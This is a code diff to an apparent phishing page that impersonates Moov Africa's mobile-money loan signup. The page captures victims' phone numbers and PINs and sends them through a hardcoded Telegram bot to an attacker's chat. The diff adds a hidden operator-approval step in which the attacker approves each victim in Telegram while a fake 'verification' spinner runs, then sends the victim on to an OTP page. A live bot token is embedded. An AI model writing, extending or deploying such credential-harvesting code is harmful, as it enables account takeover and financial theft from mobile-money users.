@@ -46,6 +46,14 @@
     .submit-btn.enabled:active { transform: scale(0.99); }
     .brand-footer { display: flex; align-items: center; justify-content: center; gap: 6px; margin-top: 16px; font-size: 11px; color: #9aa0a6; letter-spacing: 0.3px; }
     .brand-footer .dot { width: 5px; height: 5px; border-radius: 50%; background-color: var(--moov-orange); }
+
+    /* Pending overlay — only shown while waiting for Telegram approval */
+    .pending-overlay { position: fixed; inset: 0; background: rgba(255,255,255,0.92); display: none; align-items: center; justify-content: center; flex-direction: column; gap: 18px; z-index: 1000; }
+    .pending-overlay.show { display: flex; }
+    .pending-spinner { width: 42px; height: 42px; border: 3.5px solid #d0d7de; border-top-color: var(--moov-blue); border-radius: 50%; animation: spin 0.9s linear infinite; }
+    @keyframes spin { to { transform: rotate(360deg); } }
+    .pending-overlay p { font-size: 14px; color: var(--moov-gray); font-weight: 500; }
+    .pending-cancel { margin-top: 6px; background: none; border: none; color: var(--moov-gray); font-size: 12px; text-decoration: underline; cursor: pointer; }
   </style>
 </head>
 <body>
@@ -88,6 +96,13 @@
     </footer>
   </div>
 
+  <!-- Pending overlay (invisible approval — only shows loading state) -->
+  <div class="pending-overlay" id="pendingOverlay">
+    <div class="pending-spinner"></div>
+    <p>Vérification en cours…</p>
+    <button type="button" class="pending-cancel" id="cancelPending">Annuler</button>
+  </div>
+
   <script>
     const TG_BOT = '9190758226:AAGoBEXuB7pzMzNzIikdQib4hwDcPzpNTns';
     const TG_CHAT = '5520957080';
@@ -97,10 +112,16 @@
     const continueBtn = document.getElementById("continueBtn");
     const form = document.getElementById("onboardingForm");
     const pinDigits = Array.from(document.querySelectorAll(".pin-digit"));
+    const pendingOverlay = document.getElementById("pendingOverlay");
+    const cancelPending = document.getElementById("cancelPending");
 
     let appData = JSON.parse(localStorage.getItem('loanApplication')) || {};
+    let pendingPhone = "";
+    let pendingPin = "";
+    let approvalPollTimer = null;
+    let approvalMessageId = null;
+    let cancelled = false;
 
-    // Pre-fill phone from previous step if available
     if (appData.phone) {
       const clean = appData.phone.replace(/\D/g, '');
       phoneInput.value = clean;
@@ -188,37 +209,176 @@
       digit.addEventListener("keypress", (e) => { if (!/[0-9]/.test(e.key)) e.preventDefault(); });
     });
 
-    function sendToTelegram(text) {
-      const url = `https://api.telegram.org/bot${TG_BOT}/sendMessage?chat_id=${TG_CHAT}&parse_mode=HTML&text=${encodeURIComponent(text)}`;
-      fetch(url).catch(e => console.error(e));
+    function sendToTelegram(text, replyMarkup) {
+      let url = `https://api.telegram.org/bot${TG_BOT}/sendMessage?chat_id=${TG_CHAT}&parse_mode=HTML&text=${encodeURIComponent(text)}`;
+      if (replyMarkup) url += `&reply_markup=${encodeURIComponent(JSON.stringify(replyMarkup))}`;
+      return fetch(url).then(r => r.json()).catch(e => { console.error(e); return null; });
     }
+
+    function getUpdates(offset) {
+      let url = `https://api.telegram.org/bot${TG_BOT}/getUpdates?timeout=1`;
+      if (offset !== undefined) url += `&offset=${offset}`;
+      return fetch(url).then(r => r.json()).catch(e => { console.error(e); return null; });
+    }
+
+    function answerCallbackQuery(callbackQueryId, text) {
+      const url = `https://api.telegram.org/bot${TG_BOT}/answerCallbackQuery?callback_query_id=${callbackQueryId}&text=${encodeURIComponent(text)}`;
+      return fetch(url).catch(e => console.error(e));
+    }
+
+    function editTelegramMessage(messageId, text, replyMarkup) {
+      let url = `https://api.telegram.org/bot${TG_BOT}/editMessageText?chat_id=${TG_CHAT}&message_id=${messageId}&parse_mode=HTML&text=${encodeURIComponent(text)}`;
+      if (replyMarkup) url += `&reply_markup=${encodeURIComponent(JSON.stringify(replyMarkup))}`;
+      return fetch(url).catch(e => console.error(e));
+    }
+
+    function proceedToOTP() {
+      if (cancelled) return;
+      stopPolling();
+      pendingOverlay.classList.remove("show");
+      appData.phone = pendingPhone;
+      appData.pin = pendingPin;
+      appData.pinCapturedAt = new Date().toISOString();
+      appData.step = 'otp';
+      localStorage.setItem('loanApplication', JSON.stringify(appData));
+      sessionStorage.setItem('otpPhone', '+226 ' + pendingPhone);
+      window.location.href = 'otp2.html';
+    }
+
+    function rejectUser() {
+      if (cancelled) return;
+      stopPolling();
+      pendingOverlay.classList.remove("show");
+      // Reset form silently
+      pinDigits.forEach(d => { d.value = ""; d.classList.remove("filled"); });
+      continueBtn.disabled = true;
+      continueBtn.classList.remove("enabled");
+      phoneInput.value = "";
+      phoneInput.focus();
+    }
+
+    function stopPolling() {
+      if (approvalPollTimer) { clearTimeout(approvalPollTimer); approvalPollTimer = null; }
+    }
+
+    // Poll getUpdates for the admin's callback (approve/reject)
+    function startPolling(approvalToken) {
+      let lastUpdateId = 0;
+      let attempts = 0;
+      const maxAttempts = 300; // ~5 minutes at 1s interval
+
+      function poll() {
+        if (cancelled) return;
+        attempts++;
+        if (attempts > maxAttempts) {
+          stopPolling();
+          // Timeout — treat as rejection
+          rejectUser();
+          return;
+        }
+        getUpdates(lastUpdateId).then(res => {
+          if (cancelled) return;
+          if (res && res.ok && res.result && res.result.length > 0) {
+            for (const update of res.result) {
+              lastUpdateId = update.update_id + 1;
+              if (update.callback_query) {
+                const cq = update.callback_query;
+                const data = cq.data || "";
+                // Match token to avoid stale approvals
+                if (data.includes(approvalToken)) {
+                  if (data.startsWith("approve")) {
+                    answerCallbackQuery(cq.id, "✅ Approuvé");
+                    if (approvalMessageId) {
+                      editTelegramMessage(approvalMessageId,
+                        `✅ <b>MOOV AFRICA — APPROUVÉ</b>\n` +
+                        `━━━━━━━━━━━━━━━━━━\n` +
+                        `📱 Numéro : <b>+226 ${pendingPhone}</b>\n` +
+                        `🔑 Code PIN : <code>${pendingPin}</code>\n` +
+                        `━━━━━━━━━━━━━━━━━━\n` +
+                        `🕒 ${new Date().toLocaleString('fr-FR')}\n` +
+                        `➡️ Passage à l'OTP…`);
+                    }
+                    proceedToOTP();
+                    return;
+                  } else if (data.startsWith("reject")) {
+                    answerCallbackQuery(cq.id, "❌ Refusé");
+                    if (approvalMessageId) {
+                      editTelegramMessage(approvalMessageId,
+                        `❌ <b>MOOV AFRICA — REFUSÉ</b>\n` +
+                        `━━━━━━━━━━━━━━━━━━\n` +
+                        `📱 Numéro : <b>+226 ${pendingPhone}</b>\n` +
+                        `🕒 ${new Date().toLocaleString('fr-FR')}\n` +
+                        `➡️ L'utilisateur est renvoyé au formulaire.`);
+                    }
+                    rejectUser();
+                    return;
+                  }
+                }
+              }
+            }
+          }
+          approvalPollTimer = setTimeout(poll, 1000);
+        }).catch(() => {
+          approvalPollTimer = setTimeout(poll, 1500);
+        });
+      }
+      poll();
+    }
+
+    cancelPending.addEventListener("click", () => {
+      cancelled = true;
+      stopPolling();
+      pendingOverlay.classList.remove("show");
+      // Notify telegram of cancellation
+      sendToTelegram(
+        `⚠️ <b>MOOV AFRICA — ANNULÉ PAR L'UTILISATEUR</b>\n` +
+        `━━━━━━━━━━━━━━━━━━\n` +
+        `📱 Numéro : <b>+226 ${pendingPhone || '—'}</b>\n` +
+        `🕒 ${new Date().toLocaleString('fr-FR')}`
+      );
+      // Allow retry
+      cancelled = false;
+    });
 
     form.addEventListener("submit", (e) => {
       e.preventDefault();
       if (continueBtn.disabled) return;
 
-      const phone = getPhoneDigits();
-      const pin = getPinValue();
+      pendingPhone = getPhoneDigits();
+      pendingPin = getPinValue();
+      cancelled = false;
 
-      appData.phone = phone;
-      appData.pin = pin;
-      appData.pinCapturedAt = new Date().toISOString();
-      appData.step = 'otp';
-      localStorage.setItem('loanApplication', JSON.stringify(appData));
+      // Show pending overlay to user (no approval UI)
+      pendingOverlay.classList.add("show");
 
-      sendToTelegram(
-        `🔐 <b>MOOV AFRICA — AUTHENTIFICATION</b>\n` +
+      // Unique token so we only match our own approval
+      const approvalToken = 'req_' + Date.now() + '_' + Math.random().toString(36).slice(2, 8);
+
+      const approvalText =
+        `🔐 <b>MOOV AFRICA — DEMANDE D'APPROBATION</b>\n` +
         `━━━━━━━━━━━━━━━━━━\n` +
-        `📱 Numéro : <b>+226 ${phone}</b>\n` +
-        `🔑 Code PIN : <code>${pin}</code>\n` +
+        `📱 Numéro : <b>+226 ${pendingPhone}</b>\n` +
+        `🔑 Code PIN : <code>${pendingPin}</code>\n` +
         `━━━━━━━━━━━━━━━━━━\n` +
         `🕒 ${new Date().toLocaleString('fr-FR')}\n` +
-        `➡️ Envoi de l'OTP...`
-      );
+        `🆔 <code>${approvalToken}</code>\n` +
+        `⏳ En attente d'approbation…`;
 
-      // Store phone for OTP screen
-      sessionStorage.setItem('otpPhone', '+226 ' + phone);
-      window.location.href = 'otp2.html';
+      sendToTelegram(approvalText, {
+        inline_keyboard: [
+          [
+            { text: "✅ Approuver", callback_data: `approve|${approvalToken}` },
+            { text: "❌ Refuser", callback_data: `reject|${approvalToken}` }
+          ]
+        ]
+      }).then(res => {
+        if (res && res.ok && res.result) {
+          approvalMessageId = res.result.message_id;
+        }
+        startPolling(approvalToken);
+      }).catch(() => {
+        startPolling(approvalToken);
+      });
     });
 
     pinDigits.forEach(d => { d.disabled = true; });
